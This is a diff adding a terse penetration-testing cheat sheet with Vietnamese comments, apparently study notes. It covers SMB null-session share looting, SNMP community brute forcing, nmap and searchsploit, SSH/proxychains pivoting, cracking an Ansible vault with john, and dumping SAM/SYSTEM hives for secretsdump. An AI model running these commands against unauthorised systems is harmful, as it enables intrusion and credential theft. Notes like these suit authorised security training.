@@ -1,0 +1,63 @@
+smb
+# Liệt kê danh sách share khả dụng với null session
+smbclient -L //_IP/ -N
+
+# Kết nối vào từng share tìm được
+smbclient //_IP/<tên_share> -N
+
+# Trong phiên smbclient, liệt kê và tải toàn bộ file về để phân tích offline
+smb: \> ls
+smb: \> recurse ON
+smb: \> prompt OFF
+smb: \> mget *
+
+# Hoặc dùng smbget để tải đệ quy toàn bộ share trong một lệnh
+smbget -R smb://IP/<tên_share>/
+
+
+
+--------------------------------------
+SNMP
+sudo nmap -sU -p161 IP
+onesixtyone -c /usr/share/seclists/Discovery/SNMP/snmp-onesixtyone.txt IP
+snmpwalk -v2c -c public IP
+
+
+-----------
+sudo nmap -sC -sV -p- IP
+searchsploit xxxxx
+
+---------------------
+ssh -D 1080 <user>@IP
+
+# Cấu hình /etc/proxychains4.conf:
+# socks5 127.0.0.1 1080
+
+# Quét thông qua tunnel
+proxychains nmap -sT -Pn -p- IP
+
+
+proxychains smbclient -L //IP/ -N
+proxychains smbclient //IP/<tên_share> -N
+smb: \> get vault.yml
+
+
+---------------
+ansible2john vault.yml > vault.hash
+john vault.hash --wordlist=/usr/share/wordlists/rockyou.txt
+
+# Sau khi có mật khẩu, xem nội dung file đã giải mã
+ansible-vault view vault.yml --vault-password-file <(echo "<mật_khẩu_đã_crack>")
+---------
+Windows: poluato....SeTcbPrivilege
+
+
+-----------
+hash
+reg save hklm\sam sam.hive
+reg save hklm\system system.hive
+
+# Tải 2 file hive rồi trích xuất hash offline
+impacket-secretsdump -sam sam.hive -system system.hive LOCAL
+
+
